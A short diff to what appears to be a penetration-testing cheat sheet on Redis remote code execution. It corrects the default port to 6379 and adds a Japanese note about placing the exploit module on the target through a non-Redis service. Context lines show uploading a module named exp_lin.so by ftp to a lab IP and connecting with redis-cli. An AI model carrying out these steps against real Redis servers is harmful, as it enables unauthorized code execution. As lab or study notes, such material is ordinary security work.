@@ -11,7 +11,7 @@ nav_order: 6376
 
 ## Default Port
 
-- 6376
+- 6379
 
 ---
 
@@ -69,6 +69,7 @@ cd Redis-RCE
 ```
 ### upload MODULE
 For example , use ftp.
+Redis以外のサービスを用いてモジュールをターゲットに蔵置する
 
 ```zsh
 ftp 192.168.120.93
@@ -97,6 +98,7 @@ local: exp_lin.so remote: exp_lin.so
 ```
 
 ### read MODULE
+
 
 ```zsh
 redis-cli -h 192.168.120.93      
